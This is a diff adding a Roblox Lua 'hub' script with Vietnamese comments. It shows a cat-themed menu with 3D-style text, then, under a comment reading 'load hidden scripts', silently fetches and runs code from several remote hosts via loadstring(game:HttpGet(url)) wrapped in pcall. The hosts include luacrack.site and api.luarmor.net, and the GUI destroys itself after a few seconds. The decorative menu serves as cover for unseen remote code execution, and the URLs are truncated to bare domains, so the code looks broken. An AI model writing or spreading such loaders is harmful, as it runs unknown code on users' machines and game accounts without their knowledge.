@@ -1,0 +1,72 @@
+repeat task.wait() until game:IsLoaded() and game.Players.LocalPlayer:FindFirstChild("DataLoaded")
+
+-- 1. Tạo Giao diện Nền Mèo & Chữ 3D
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "TenLieuMenu"
+ScreenGui.Parent = game.CoreGui
+
+-- Hình nền mèo cute
+local Background = Instance.new("ImageLabel")
+Background.Size = UDim2.new(0, 300, 0, 150) -- Kích thước khung menu
+Background.Position = UDim2.new(0.5, -150, 0.4, -75)
+Background.Image = "rbxassetid://18635532585" -- Thay ID mèo bạn thích tại đây
+Background.BackgroundTransparency = 0.2
+Background.Parent = ScreenGui
+
+-- Bo góc cho menu
+local Corner = Instance.new("UICorner")
+Corner.CornerRadius = UDim.new(0, 15)
+Corner.Parent = Background
+
+-- 2. Tạo hiệu ứng CHỮ 3D (Shadow Effect)
+local function Create3DText(text, pos)
+    -- Lớp bóng (Shadow)
+    local shadow = Instance.new("TextLabel")
+    shadow.Text = text
+    shadow.Font = Enum.Font.FredokaOne -- Font tròn trịa hợp với mèo
+    shadow.TextSize = 35
+    shadow.TextColor3 = Color3.fromRGB(50, 50, 50) -- Màu bóng tối
+    shadow.Position = pos + UDim2.new(0, 3, 0, 3) -- Lệch một chút tạo khối
+    shadow.BackgroundTransparency = 1
+    shadow.Size = UDim2.new(1, 0, 0, 50)
+    shadow.Parent = Background
+
+    -- Lớp chữ chính (Main Text)
+    local mainText = Instance.new("TextLabel")
+    mainText.Text = text
+    mainText.Font = Enum.Font.FredokaOne
+    mainText.TextSize = 35
+    mainText.TextColor3 = Color3.fromRGB(255, 255, 255) -- Màu trắng nổi bật
+    mainText.Position = pos
+    mainText.BackgroundTransparency = 1
+    mainText.Size = UDim2.new(1, 0, 0, 50)
+    mainText.Parent = Background
+end
+
+Create3DText("TÊN LIỄU", UDim2.new(0, 0, 0.3, 0))
+
+-- 3. Load các Script ngầm
+local scripts = {
+    "https://raw.githubusercontent.com",
+    "https://raw.githubusercontent.com",
+    "https://raw.githubusercontent.com",
+    "https://github.com",
+    "https://luacrack.site",
+    "https://api.luarmor.net"
+}
+
+for _, url in pairs(scripts) do
+    task.spawn(function()
+        pcall(function() loadstring(game:HttpGet(url))() end)
+    end)
+end
+
+-- Thông báo hệ thống
+game.StarterGui:SetCore("SendNotification", {
+    Title = "Tên Liễu Hub",
+    Text = "Đang chạy giao diện 3D Mèo Nhỏ...",
+    Duration = 3
+})
+
+task.wait(5)
+ScreenGui:Destroy()
